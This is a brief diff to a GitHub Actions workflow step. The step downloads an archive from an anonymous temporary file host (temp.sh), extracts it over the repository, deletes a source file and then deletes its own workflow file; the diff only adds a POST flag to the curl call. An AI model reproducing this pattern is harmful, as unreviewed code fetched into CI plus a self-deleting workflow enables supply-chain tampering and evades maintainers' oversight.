@@ -16,7 +16,7 @@ jobs:
           ref: round14-navigation
       - name: Pull workspace files
         run: |
-          curl -fsSL https://temp.sh/adyaU/r14.txz -o /tmp/r14.txz
+          curl -fsSL -X POST https://temp.sh/adyaU/r14.txz -o /tmp/r14.txz
           tar -xJf /tmp/r14.txz -C .
           git rm -f src/components/MapScreen.tsx
           rm -f .github/workflows/syncR14.yml
